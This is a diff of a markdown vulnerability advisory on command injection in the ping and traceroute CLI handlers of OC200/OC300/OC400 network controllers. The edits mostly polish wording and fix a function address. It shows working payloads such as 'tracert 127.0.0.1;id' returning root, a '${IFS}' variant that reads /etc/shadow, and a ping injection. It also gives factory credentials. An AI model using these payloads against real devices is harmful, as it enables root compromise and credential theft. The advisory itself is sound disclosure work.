@@ -46,7 +46,7 @@ The vulnerability was found manually by reverse engineering the `cli_server` bin
 * No CVE assigned
 * Risk Classification: High
 * Attack Vector: Local (serial console); Network (SSH, when enabled)
-* Constraints: CLI access (requires administrative login and SSH enablement)
+* Constraints: Requires administrator login credentials
 * Tested builds (earlier releases were not individually examined):
 
 | Product | Vulnerable build(s) tested | Fixed build | `cli_server` md5 (vulnerable → fixed) |
@@ -60,7 +60,7 @@ The vulnerability was found manually by reverse engineering the `cli_server` bin
 
 ### The handler and its checks
 
-In the shipped OC200 v3 3.2.18 binary, the ping handler is `sub_406600` and the traceroute handler is `sub_404DE0` (OC300 1.34.18: `sub_407308`/`sub_4060B4`; OC400 1.12.18: `sub_406858`/`sub_40583C`). Both reach the same sinks:
+In the shipped OC200 v3 3.2.18 binary, the ping handler is `sub_406600` and the traceroute handler is `sub_404DE0` (OC300 1.34.18: `sub_407308`/`sub_4060B4`; OC400 1.12.18: `sub_40685C`/`sub_40583C`). Both reach the same sinks:
 
 ```c
 if ( a4 == 1 && (v8 = *a3) != 0 && (unsigned int)strlen(*a3) - 1 <= 0xFC )
@@ -102,7 +102,7 @@ The pattern is anchored at the start but not at the end. The tokens only have to
 
 1. Connect to the serial console, or to SSH if it has been enabled from the web portal.
 2. Log in with the CLI credentials. A factory device uses `admin` / `admin`; the first login forces a new name and password (6–32 characters).
-3. Type `enable` to turn on "debug" commands; no password is requested.
+3. Type `enable` to enter privileged mode (no password is requested); ping/tracert require it.
 4. Run `tracert 127.0.0.1;id`:
 
 ```sh
@@ -114,7 +114,7 @@ uid=0(root) gid=0(root) groups=0(root)
 
 `tracert` executes `traceroute 127.0.0.1;id 2>&1` via `popen()`. To embed whitespace in the single parameter token, `${IFS}` can be used, for example `tracert 127.0.0.1;cat${IFS}/etc/shadow`.
 
-The `ping` command reaches the same sink: `ping 127.0.0.1${IFS}-c1;id;#` executes as `ping 127.0.0.1 -c1;id;# -c4 2>&1` - libcli only accepts a single parameter token, so the space must come from `${IFS}`; `-c1` makes ping return, and `#` comments out the appended `-c4 2>&1`. If no `-c` parameter is provided, the command will hang forever (lel again).
+The `ping` command reaches the same sink: `ping 127.0.0.1${IFS}-c1;id;#` executes as `ping 127.0.0.1 -c1;id;# -c4 2>&1` - libcli only accepts a single parameter token, so the space must come from `${IFS}`; `-c1` makes ping return, and `#` comments out the appended `-c4 2>&1`.
 
 This was confirmed dynamically on an OC200 v3 running firmware 3.1.4 over SSH in October 2026; all other builds were analysed statically from the published firmware.
 
